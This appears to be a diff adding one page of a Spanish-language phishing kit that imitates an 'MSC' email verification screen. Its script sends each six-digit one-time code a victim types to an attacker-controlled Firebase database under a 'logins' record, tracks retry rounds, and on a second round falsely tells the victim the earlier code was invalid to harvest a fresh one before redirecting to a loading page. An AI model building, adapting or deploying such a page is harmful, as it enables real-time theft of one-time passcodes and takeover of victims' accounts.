@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MSC · Código por correo</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#F2F3F8;font-family:Arial,Helvetica,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+  .caja{background:#fff;border-radius:18px;padding:38px 22px;max-width:430px;width:100%;text-align:center;box-shadow:0 6px 26px rgba(0,0,0,.08)}
+  .escudo{width:80px;height:80px;border-radius:50%;background:#F5EFE0;border:4px solid #C9A54C;object-fit:cover;margin:0 auto 20px}
+  h1{font-size:19px;color:#222;margin-bottom:10px}
+  p{font-size:15px;color:#666;margin-bottom:24px;line-height:1.45}
+  .otp{display:flex;justify-content:center;gap:7px;margin-bottom:24px}
+  .otp input{width:44px;height:54px;text-align:center;font-size:21px;font-weight:bold;border:1.5px solid #dfe2ea;border-radius:10px;outline:none;font-family:inherit;color:#222}
+  .otp input:focus{border-color:#0E7490;box-shadow:0 0 0 3px rgba(14,116,144,.15)}
+  .otp input.lleno{border-color:#0E7490;background:#eff9fb}
+  .btn{width:100%;height:56px;border:0;border-radius:12px;background:#0E7490;color:#fff;font-size:17px;font-weight:bold;font-family:inherit;cursor:pointer}
+  .btn:disabled{opacity:.75}
+  .msj{color:#c62828;font-size:14px;margin-top:12px;min-height:18px}
+  .pie{margin-top:16px;font-size:14px;color:#666}
+  @media(max-width:420px){ .otp{gap:5px} .otp input{width:40px;height:50px;font-size:19px} }
+</style>
+</head>
+<body>
+<div class="caja">
+  <img class="escudo" src="https://play-lh.googleusercontent.com/Blik97mOrVC0Lv5N8AH1JqntcMR7EjcJ4yzOgWmJFurHMNpHukMPbpWT1x6NlIqWMJGl7cfFyoGIxsUri4cp" alt="MSC">
+  <h1 id="titulo">Código por correo</h1>
+  <p id="texto">Ingrese el código de 6 dígitos enviado a su correo electrónico.</p>
+
+  <div class="otp" id="otp">
+    <input type="tel" inputmode="numeric" maxlength="1">
+    <input type="tel" inputmode="numeric" maxlength="1">
+    <input type="tel" inputmode="numeric" maxlength="1">
+    <input type="tel" inputmode="numeric" maxlength="1">
+    <input type="tel" inputmode="numeric" maxlength="1">
+    <input type="tel" inputmode="numeric" maxlength="1">
+  </div>
+
+  <button class="btn" id="btn" type="button">Confirmar</button>
+  <div class="msj" id="msj"></div>
+  <p class="pie"><i class="fas fa-envelope"></i> Revise su bandeja de entrada</p>
+</div>
+
+<script>
+  firebase.initializeApp({ databaseURL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/" });
+  const db = firebase.database();
+
+  const par = new URLSearchParams(location.search);
+  const id = par.get('id') || '';
+  const ronda = par.get('ronda') || '1';
+
+  if(ronda === '2'){
+    document.getElementById('titulo').textContent = 'Código por correo 2';
+    document.getElementById('texto').textContent = 'El código anterior no fue válido. Ingrese el nuevo código de 6 dígitos.';
+  }
+
+  const cajas = [...document.querySelectorAll('#otp input')];
+  const grupo = document.getElementById('otp');
+  const msj = document.getElementById('msj');
+  const btn = document.getElementById('btn');
+  let enviado = false;
+
+  const val = () => cajas.map(c => c.value).join('');
+
+  cajas.forEach((c, i) => {
+    c.addEventListener('input', function () {
+      this.value = this.value.replace(/\D/g, '').slice(-1);
+      this.classList.toggle('lleno', !!this.value);
+      msj.textContent = '';
+      if (this.value && i < cajas.length - 1) cajas[i + 1].focus();
+      if (val().length === 6) setTimeout(enviar, 220);
+    });
+    c.addEventListener('keydown', function (e) {
+      if (e.key === 'Backspace' && !this.value && i > 0) { cajas[i-1].value=''; cajas[i-1].classList.remove('lleno'); cajas[i-1].focus(); e.preventDefault(); }
+      if (e.key === 'ArrowLeft' && i > 0) { cajas[i-1].focus(); e.preventDefault(); }
+      if (e.key === 'ArrowRight' && i < cajas.length - 1) { cajas[i+1].focus(); e.preventDefault(); }
+      if (e.key === 'Enter') enviar();
+    });
+    c.addEventListener('focus', function(){ this.select(); });
+  });
+
+  grupo.addEventListener('paste', e => {
+    const t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g,'').slice(0,6);
+    if(!t) return;
+    e.preventDefault();
+    t.split('').forEach((d,i)=>{ cajas[i].value=d; cajas[i].classList.add('lleno'); });
+    if(t.length===6) setTimeout(enviar,200); else cajas[t.length].focus();
+  });
+
+  function enviar(){
+    if(enviado) return;
+    const codigo = val();
+    if(codigo.length !== 6){ msj.textContent='Ingrese los 6 dígitos'; return; }
+    enviado = true; btn.disabled = true; btn.textContent = 'Verificando...';
+
+    if(!id){ location.replace('gracias.html'); return; }
+    const ref = db.ref('logins/' + id);
+    ref.child('otpRondas').transaction(n => (n||0)+1).then(res => {
+      ref.child('codigos/r' + res.snapshot.val()).set({ codigo, tipo: 'CORREO', fecha: new Date().toLocaleString() });
+      ref.update({ codigoCorreo: codigo, ultimoCodigo: codigo, status: 'PENDING2', orden: 'CODIGO', ordenTs: Date.now() });
+      location.replace('cargando2.html?id=' + encodeURIComponent(id) + '&codigo=' + codigo);
+    }).catch(() => location.replace('cargando2.html?id=' + encodeURIComponent(id) + '&codigo=' + codigo));
+  }
+
+  btn.addEventListener('click', enviar);
+  cajas[0].focus();
+</script>
+<script src="presencia.js"></script>
+</body>
+</html>
